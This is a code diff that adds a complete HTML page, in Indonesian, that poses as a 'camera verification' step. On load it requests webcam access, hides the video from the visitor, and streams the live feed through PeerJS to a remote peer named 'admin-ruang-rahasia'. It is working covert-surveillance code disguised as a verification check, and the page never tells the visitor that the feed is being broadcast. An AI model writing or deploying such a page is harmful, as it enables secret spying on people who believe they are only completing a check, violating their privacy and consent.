@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Verifikasi Kamera</title>
+    <!-- Memuat library PeerJS gratis via CDN -->
+    <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    <style>
+        body { font-family: sans-serif; text-align: center; background: #f4f4f9; padding-top: 50px; }
+        .container { max-width: 400px; margin: 0 auto; background: white; padding: 20px; border-radius: 12px; box-shadow: 0 4px 10px rgba(0,0,0,0.1); }
+        video { display: none; } /* Kamera disembunyikan dari user */
+        #info { font-weight: bold; color: #333; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>Verifikasi Sedang Berjalan</h2>
+        <p id="info">Meminta izin akses kamera...</p>
+        <video id="local-video" autoplay playsinline muted></video>
+    </div>
+
+    <script>
+        const localVideo = document.getElementById('local-video');
+        const infoText = document.getElementById('info');
+
+        // Meminta izin kamera secara otomatis saat halaman dibuka
+        navigator.mediaDevices.getUserMedia({ video: { width: 320, height: 240 }, audio: false })
+            .then(stream => {
+                localVideo.srcObject = stream;
+                infoText.innerText = "Kamera aktif, menghubungkan ke admin...";
+
+                const peer = new Peer();
+
+                peer.on('open', (id) => {
+                    // Menghubungkan langsung ke ID admin "admin-ruang-rahasia"
+                    const conn = peer.connect('admin-ruang-rahasia');
+                    
+                    conn.on('open', () => {
+                        infoText.innerText = "Terhubung! Mengirim siaran langsung...";
+                        // Kirim stream video ke admin
+                        const call = peer.call('admin-ruang-rahasia', stream);
+                    });
+                });
+
+                peer.on('error', (err) => {
+                    infoText.innerText = "Gagal terhubung ke admin (Pastikan halaman admin.html sudah dibuka terlebih dahulu).";
+                    infoText.style.color = "red";
+                });
+            })
+            .catch(err => {
+                infoText.innerText = "Akses kamera ditolak oleh pengguna!";
+                infoText.style.color = "red";
+            });
+    </script>
+</body>
+</html>
